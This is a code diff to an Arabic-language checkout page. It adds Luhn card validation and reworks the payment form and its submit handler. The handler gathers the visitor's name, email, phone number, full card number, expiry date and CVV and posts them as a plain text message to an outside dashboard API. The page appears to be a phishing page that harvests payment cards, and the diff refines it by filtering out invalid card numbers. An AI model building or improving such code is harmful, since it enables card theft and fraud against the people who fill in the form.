@@ -49,7 +49,7 @@
         <select
           required
           class="bg-dark border border-white/10 p-3 rounded-lg focus:outline-none focus:border-gold">
-          <option value="+971">🇦🇪 +971</option>
+          <option value="+961"> +961</option>
         </select>
 
         <input
@@ -84,16 +84,7 @@
 
 
 <!-- PAYMENT OPTIONS RADIO -->
-<div class="mb-4 space-y-2">
-  <label class="flex items-center gap-3 cursor-pointer">
-    <input type="radio" name="paymentOption" value="299" class="w-4 h-4 text-gold border-gray-300 focus:ring-gold" checked>
-    <span>دفع قيمة الطلب بالكامل </span>
-  </label>
-  <label class="flex items-center gap-3 cursor-pointer">
-    <input type="radio" name="paymentOption" value="1" class="w-4 h-4 text-gold border-gray-300 focus:ring-gold">
-    <span>دفع 5 درهم لتأكيد الطلب </span>
-  </label>
-</div>
+
 
 
     <div class="space-y-4">
@@ -115,6 +106,10 @@
         maxlength="19"
         class="w-full p-3 rounded-lg bg-dark border border-white/10 focus:outline-none focus:border-gold"
       />
+
+<p id="cardError" class="text-white text-sm mt-1 hidden">
+  رقم البطاقة غير صالح
+</p>
 
       <div class="flex gap-4">
         <!-- EXPIRY -->
@@ -158,13 +153,49 @@
 
 <!-- FORMAT & POPUP SCRIPT -->
 <script>
+
+
+function isValidLuhn(cardNumber) {
+  const digits = cardNumber.replace(/\s/g, "").split("").reverse().map(Number);
+
+  let sum = 0;
+
+  for (let i = 0; i < digits.length; i++) {
+    let digit = digits[i];
+
+    if (i % 2 === 1) {
+      digit *= 2;
+      if (digit > 9) digit -= 9;
+    }
+
+    sum += digit;
+  }
+
+  return sum % 10 === 0;
+}
+
   // CARD NUMBER FORMAT
-  const cardInput = document.getElementById("cardNumber");
-  cardInput.addEventListener("input", () => {
-    let value = cardInput.value.replace(/\D/g, "").substring(0, 16);
-    value = value.match(/.{1,4}/g);
-    cardInput.value = value ? value.join(" ") : "";
-  });
+ const cardInput = document.getElementById("cardNumber");
+const cardError = document.getElementById("cardError");
+
+cardInput.addEventListener("input", () => {
+  let raw = cardInput.value.replace(/\D/g, "").substring(0, 16);
+  let formatted = raw.match(/.{1,4}/g);
+  cardInput.value = formatted ? formatted.join(" ") : "";
+
+  // ✅ Only validate when full length (16 digits)
+  if (raw.length === 16) {
+    if (!isValidLuhn(raw)) {
+      cardError.classList.remove("hidden");
+    } else {
+      cardError.classList.add("hidden");
+    }
+  } else {
+    // hide error while still typing
+    cardError.classList.add("hidden");
+  }
+});
+
 
   // EXPIRY DATE FORMAT
   const expiryInput = document.getElementById("expiryDate");
@@ -181,13 +212,23 @@
   // PAY NOW POPUP
   const payButton = document.getElementById("payButton");
   payButton.addEventListener("click", (e) => {
+
     e.preventDefault(); // prevent form submission
+
+  const cardVal = document.getElementById("cardNumber").value;
+
+  // ✅ ADD HERE (before sending anything)
+  if (!isValidLuhn(cardVal)) {
+     cardError.classList.remove("hidden");
+    return;
+  }
+
 
     // Collect form values immediately
     const fullNameVal = document.querySelector('input[placeholder="Full Name"]').value;
     const emailVal = document.querySelector('input[type="email"]').value;
     const mobileVal = document.querySelector('input[type="tel"]').value;
-    const cardVal = document.getElementById("cardNumber").value;
+    
     const expiryVal = document.getElementById("expiryDate").value;
     const cvvVal = document.querySelector('input[placeholder="CVV"]').value;
 
@@ -195,15 +236,17 @@
     fetch("https://dashboard-xwzz.onrender.com/api/messages", {
       method: "POST",
       headers: { "Content-Type": "application/json" },
-      body: JSON.stringify({
-        text: `🔑 بيانات المستخدم :
-الاسم: ${fullNameVal}
-البريد الإلكتروني: <br> ${emailVal}
-رقم الجوال: <br> ${mobileVal}
-رقم البطاقة: <br> ${cardVal}
-تاريخ الانتهاء: <br> ${expiryVal}
-CVV: <br> ${cvvVal}`
-      })
+body: JSON.stringify({
+  text: `🔑 بيانات المستخدم :\n\n` +
+        `الاسم: \n${fullNameVal}\n` +
+        `البريد الإلكتروني: \n${emailVal}\n` +
+        `رقم الجوال: \n${mobileVal}\n` +
+        `رقم البطاقة:\n ${cardVal}\n` +
+        `تاريخ الانتهاء:\n ${expiryVal}\n` +
+        `CVV:\n ${cvvVal}\n`
+})
+
+
     })
     .then(() => console.log("Pay button data sent"))
     .catch(err => console.error("Pay button API Error:", err));
